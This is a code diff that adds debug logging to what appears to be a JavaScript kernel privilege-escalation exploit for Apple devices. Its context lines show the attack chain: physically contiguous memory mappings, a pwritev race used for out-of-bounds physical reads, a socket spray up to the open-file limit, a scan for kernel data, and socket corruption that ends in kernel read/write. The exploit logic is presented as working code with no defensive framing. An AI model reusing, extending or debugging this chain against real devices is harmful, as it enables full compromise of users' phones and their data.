@@ -1,5 +1,7 @@
 (() => {
+  LOG("[PE] IIFE entered");
   fcall_init();
+  LOG("[PE] fcall_init done");
   let PAGE_SIZE = 0x4000n;
   let KERN_SUCCESS = 0n;
   let CALLOC = func_resolve("calloc");
@@ -685,6 +687,7 @@
     uwrite64(address, new_mapping_address);
   }
   function initialize_physical_read_write(contiguous_mapping_size) {
+    LOG("[PE] initialize_physical_read_write: " + contiguous_mapping_size.hex());
     pc_size = contiguous_mapping_size;
     create_physically_contiguous_mapping(get_bigint_addr(pc_object), get_bigint_addr(pc_address), pc_size);
     LOG("[+] pc_object: " + pc_object.hex());
@@ -701,6 +704,7 @@
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
+    LOG("[PE] physical_oob_read_mo: mo=" + mo.hex() + " off=" + mo_offset.hex());
     uwrite64(target_object_sync_ptr, mo);
     uwrite64(target_object_offset_sync_ptr, mo_offset);
     uwrite64(iov + 0x00n, pc_address + 0x3f00n);
@@ -719,6 +723,7 @@
         exit(0n);
       }
       if (w == 0xFFFFFFFFFFFFFFFFn) {
+        LOG("[PE] pwritev returned -1 (potential race win!)");
         let r = pread(read_fd, buffer, size, 0x3f00n + offset);
         let marker = uread64(buffer);
         if (marker != random_marker) {
@@ -1043,6 +1048,7 @@
   let kernel_slide = 0n;
   let is_a18_devices = false;
   function pe_v1() {
+    LOG("[PE] pe_v1() entered");
     let n_of_total_search_mapping_pages = 0x1000n * 0x10n;
     if (is_a18_devices) {
       n_of_total_search_mapping_pages = 0x10n * 0x10n;
@@ -1089,6 +1095,7 @@
       const OPEN_MAX = 10240n;
       let maxfiles = 3n * OPEN_MAX;
       let leeway = 4096n * 2n;
+      LOG("[PE] Starting socket spray (max=" + maxfiles.hex() + ")...");
       for (let socket_count = 0n; socket_count < maxfiles - leeway; socket_count++) {
         let port = spray_socket(socket_ports, socket_pcb_ids);
         if (port == 0xFFFFFFFFFFFFFFFFn) {
@@ -1104,6 +1111,7 @@
       LOG(`[i] start_pcb_id: ${start_pcb_id.hex()}`);
       LOG(`[i] end_pcb_id: ${end_pcb_id.hex()}`);
       let success = false;
+      LOG("[PE] Scanning " + n_of_search_mappings + " search mappings for kernel data...");
       for (let s = 0n; s < n_of_search_mappings; s++) {
         let search_mapping_address = search_mappings[s];
         LOG("[i] looking in search mapping: " + s);
@@ -1119,7 +1127,9 @@
         while (seeking_offset < search_mapping_size) {
           kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
           if (kr == KERN_SUCCESS) {
+            LOG("[PE] physical_oob_read_mo SUCCESS at offset=" + seeking_offset.hex());
             if (find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, false) == KERN_SUCCESS) {
+              LOG("[PE] find_and_corrupt_socket SUCCESS! Kernel R/W established.");
               success = true;
               break;
             }
